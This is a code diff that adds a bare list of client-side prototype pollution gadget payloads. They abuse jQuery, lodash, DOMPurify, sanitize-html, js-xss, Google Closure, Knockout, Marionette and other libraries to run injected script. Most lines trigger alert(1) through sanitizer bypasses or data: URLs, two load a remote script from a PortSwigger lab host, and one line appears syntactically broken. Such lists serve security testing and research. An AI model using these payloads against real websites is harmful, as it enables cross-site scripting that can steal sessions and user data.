@@ -1,0 +1,23 @@
+<script>Object.prototype.innerHTML = '<img/src/onerror=alert(1)>';</script>
+<script>Object.prototype.preventDefault='x';Object.prototype.handleObj='x';Object.prototype.delegateTarget='<img/src/onerror=alert(1)>';/* No extra code needed for jQuery 1 & 2 */$(document).off('foobar');</script>
+<script>Object.prototype.div=['1','<img src onerror=alert(1)>','1']</script><script>$('<div x="x"></div>')</script>
+<script>Object.prototype.url = ['data:,alert(1)//'];Object.prototype.dataType = 'script';</script><script>$.get('https://google.com/');$.post('https://google.com/');</script>
+<script>Object.prototype.src = ['data:,alert(1)//']</script><script>$.getScript('https://google.com/')</script>
+<script>Object.prototype.url = 'data:,alert(1)//'</script><script>$.getScript('https://google.com/')</script>
+<script>Object.prototype.srcdoc=['<script>alert(1)<\/script>']</script><div class="g-recaptcha" data-sitekey="your-site-key"/>
+<script>Object.prototype.hif = ['javascript:alert(document.domain)'];</script>
+<script>Object.prototype.attrs = {src:1};Object.prototype.src='https://portswigger-labs.net/xss/xss.js'</script>
+<script>Object.prototype.BOOMR = 1;Object.prototype.url='https://portswigger-labs.net/xss/xss.js'</script>
+<script>Object.prototype.sourceURL = '\u2028\u2029alert(1)'</script><script>_.template('test')</script>
+<script>Object.prototype['*'] = ['onload']</script><script>document.write(sanitizeHtml('<iframe onload=alert(1)>'))</script>
+<script>Object.prototype.whiteList = {img: ['onerror', 'src']}</script><script>document.write(filterXSS('<img src onerror=alert(1)>'))</script>
+<script>Object.prototype.ALLOWED_ATTR = ['onerror', 'src']</script><script>document.write(DOMPurify.sanitize('<img src onerror=alert(1)>'))</script>
+<script>Object.prototype.documentMode = 9</script>
+<script>const html = '<img src onerror=alert(1)>';const sanitizer = new goog.html.sanitizer.HtmlSanitizer();const sanitized = sanitizer.sanitize(html);const node = goog.dom.safeHtmlToNode(sanitized);document.body.append(node);</script>
+<script>Object.prototype.CLOSURE_BASE_PATH = 'data:,alert(1)//';</script>
+<script>Object.prototype.tagName = 'img'Object.prototype.src = ['x:x']Object.prototype.onerror = ['alert(1)']</script><script>(function() {var View = Mn.View.extend({template: '#template-layout'});var App = Mn.Application.extend({region: '#app', onStart: function() {this.showView(new View());}});var app = new App();app.start();})();</script><div id="template-layout" type="x-template/underscore">xxx</div>
+<script>Object.prototype.src='data:,alert(1)//'</script>
+<script>Object.prototype.onload = 'alert(1)'</script>
+<script>Object.prototype.script = [1,'<img/src/onerror=alert(1)>','<img/src/onerror=alert(2)>']</script>
+<strong data-bind="text:'hello'"></strong><script>Object.prototype[4]="a':1,[alert(1)]:1,'b";Object.prototype[5]=',';</script><script>ko.applyBindings({})</script>
+<script>Object.prototype.on = 'click';$('body').on('click', function() { alert('Injected Event'); });$('body').trigger('click');</script>
